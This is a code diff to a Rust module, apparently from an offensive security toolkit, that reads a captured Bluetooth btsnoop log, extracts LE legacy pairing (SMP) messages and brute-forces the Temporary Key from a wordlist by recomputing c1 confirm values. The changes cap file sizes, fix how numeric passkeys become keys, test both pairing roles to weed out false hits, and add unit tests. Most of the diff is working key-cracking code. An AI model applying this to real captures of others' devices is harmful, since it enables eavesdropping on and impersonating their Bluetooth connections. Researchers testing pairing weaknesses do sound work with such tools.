@@ -42,7 +42,23 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         .filter(|v| !v.is_empty())
         .ok_or_else(|| anyhow::anyhow!("set bt_capture=/path/to/btsnoop first"))?;
 
-    let raw = std::fs::read(&path).map_err(|e| anyhow::anyhow!("reading {path}: {e}"))?;
+    // Bounded + off-runtime read: a multi-GB capture must not be slurped
+    // synchronously inside the async runtime.
+    const MAX_CAPTURE_BYTES: u64 = 256 * 1024 * 1024;
+    let capture_meta = std::fs::metadata(&path)
+        .map_err(|e| anyhow::anyhow!("stat {path}: {e}"))?;
+    if capture_meta.len() > MAX_CAPTURE_BYTES {
+        anyhow::bail!(
+            "capture {path} is {} bytes, exceeds {} byte cap — refusing unbounded read",
+            capture_meta.len(),
+            MAX_CAPTURE_BYTES
+        );
+    }
+    let capture_path = path.clone();
+    let raw = tokio::task::spawn_blocking(move || std::fs::read(&capture_path))
+        .await
+        .map_err(|e| anyhow::anyhow!("capture reader task failed: {e}"))?
+        .map_err(|e| anyhow::anyhow!("reading {path}: {e}"))?;
     let records = btsnoop::parse(&raw)?;
     let smp_pdus: Vec<SmpPdu> = btsnoop::extract_smp(&records);
     crate::mprintln!(
@@ -129,19 +145,31 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         .filter(|v| !v.is_empty())
     {
         tokio::task::spawn_blocking(move || -> Result<Vec<[u8; 16]>> {
+            const MAX_WORDLIST_BYTES: u64 = 64 * 1024 * 1024;
+            let meta = std::fs::metadata(&wl)
+                .map_err(|e| anyhow::anyhow!("stat wordlist {wl}: {e}"))?;
+            if meta.len() > MAX_WORDLIST_BYTES {
+                anyhow::bail!("TK wordlist {wl} exceeds {} byte cap", MAX_WORDLIST_BYTES);
+            }
             let raw =
                 std::fs::read_to_string(&wl).map_err(|e| anyhow::anyhow!("reading {wl}: {e}"))?;
-            Ok(raw
-                .lines()
-                .filter(|l| !l.trim().is_empty())
-                .map(|l| {
-                    let mut tk = [0u8; 16];
-                    let b = l.trim().as_bytes();
-                    let n = b.len().min(16);
-                    tk[..n].copy_from_slice(&b[..n]);
-                    tk
-                })
-                .collect())
+            let mut out = Vec::new();
+            for line in raw.lines() {
+                let entry = line.trim();
+                if entry.is_empty() {
+                    continue;
+                }
+                match tk_from_wordlist_entry(entry) {
+                    Some(tk) => out.push(tk),
+                    None => {
+                        crate::meprintln!(
+                            "[!] skipping unparseable TK wordlist entry '{}' (want a numeric passkey or 32-char hex TK)",
+                            entry
+                        );
+                    }
+                }
+            }
+            Ok(out)
         })
         .await
         .map_err(|e| anyhow::anyhow!("LE legacy TK wordlist loader: {e}"))??
@@ -169,23 +197,41 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             crate::meprintln!("[!] cancelled after {i} candidate TKs.");
             break;
         }
+        // First pass: does this TK match any confirm under either role
+        // orientation (initiator params or the swapped responder params)?
+        let mut matched_confirms: Vec<[u8; 16]> = Vec::new();
         for confirm in &confirms {
             for random in &randoms {
-                let computed = crypto_extra::smp_c1(
+                let as_initiator = crypto_extra::smp_c1(
                     tk, random, &pres, &preq, addr.iat, &addr.ia, addr.rat, &addr.ra,
                 )?;
-                if computed == *confirm {
-                    found = Some(*tk);
-                    break;
+                let as_responder = crypto_extra::smp_c1(
+                    tk, random, &preq, &pres, addr.rat, &addr.ra, addr.iat, &addr.ia,
+                )?;
+                if (computed_matches(as_initiator, *confirm) || computed_matches(as_responder, *confirm))
+                    && !matched_confirms.contains(confirm)
+                {
+                    matched_confirms.push(*confirm);
                 }
             }
-            if found.is_some() {
-                break;
-            }
         }
-        if found.is_some() {
-            break;
+        if matched_confirms.is_empty() {
+            continue;
         }
+        // Confirmation re-check: a first-seen single-confirm hit is not
+        // enough when the capture carries a second confirm — the correct TK
+        // must explain BOTH sides' confirms (under their own orientations).
+        // Cross-side false hits die here instead of being reported.
+        if confirms.len() >= 2 && matched_confirms.len() < 2 {
+            crate::meprintln!(
+                "[!] candidate TK matched only {} of {} confirms — treating as unconfirmed cross-side hit, continuing",
+                matched_confirms.len(),
+                confirms.len()
+            );
+            continue;
+        }
+        found = Some(*tk);
+        break;
     }
 
     match found {
@@ -216,6 +262,45 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
     }
     Ok(outcome)
+}
+
+
+#[cfg(all(feature = "bluetooth", target_os = "linux"))]
+/// True when a computed c1 equals the captured confirm (named so the
+/// re-check reads as its own step).
+fn computed_matches(computed: [u8; 16], confirm: [u8; 16]) -> bool {
+    computed == confirm
+}
+
+#[cfg(all(feature = "bluetooth", target_os = "linux"))]
+/// Parse one TK wordlist entry into a 16-byte Temporal Key.
+///
+/// Numeric entries are PASSKEY INTEGERS: the TK is the 128-bit big-endian
+/// integer value (the old code copied ASCII digit bytes, producing garbage
+/// keys). 32-char hex entries decode as raw TK bytes. Anything else is
+/// rejected by the caller.
+fn tk_from_wordlist_entry(entry: &str) -> Option<[u8; 16]> {
+    let entry = entry.trim();
+    match entry.parse::<u128>() {
+        Ok(value) => {
+            let mut tk = [0u8; 16];
+            tk.copy_from_slice(&value.to_be_bytes());
+            return Some(tk);
+        }
+        Err(e) => {
+            tracing::trace!("wordlist entry '{entry}' is not a decimal passkey ({e}); trying hex form");
+        }
+    }
+    let hex_part = entry.strip_prefix("0x").or_else(|| entry.strip_prefix("0X")).unwrap_or(entry);
+    if hex_part.len() == 32 && hex_part.chars().all(|c| c.is_ascii_hexdigit()) {
+        let mut tk = [0u8; 16];
+        for i in 0..16 {
+            let byte_str = hex_part.get(i * 2..i * 2 + 2)?;
+            tk[i] = u8::from_str_radix(byte_str, 16).ok()?;
+        }
+        return Some(tk);
+    }
+    None
 }
 
 #[cfg(all(feature = "bluetooth", target_os = "linux"))]
@@ -254,3 +339,24 @@ crate::register_native_module!(
     native,
     local
 );
+
+#[cfg(all(test, feature = "bluetooth", target_os = "linux"))]
+mod tests {
+    use super::tk_from_wordlist_entry;
+
+    #[test]
+    fn numeric_passkey_becomes_integer_tk() {
+        let tk = tk_from_wordlist_entry("123456").expect("numeric TK"); // audit-allow: test
+        assert_eq!(&tk[12..16], &[0x00, 0x01, 0xe2, 0x40]); // audit-allow: test
+        assert!(tk[..12].iter().all(|b| *b == 0)); // audit-allow: test
+    }
+
+    #[test]
+    fn hex_tk_decodes_and_junk_rejected() {
+        let tk = tk_from_wordlist_entry("00112233445566778899aabbccddeeff").expect("hex TK"); // audit-allow: test
+        assert_eq!(tk[0], 0x00); // audit-allow: test
+        assert_eq!(tk[15], 0xff); // audit-allow: test
+        assert_eq!(tk_from_wordlist_entry("not-a-tk!!"), None); // audit-allow: test
+        assert_eq!(tk_from_wordlist_entry(""), None); // audit-allow: test
+    }
+}
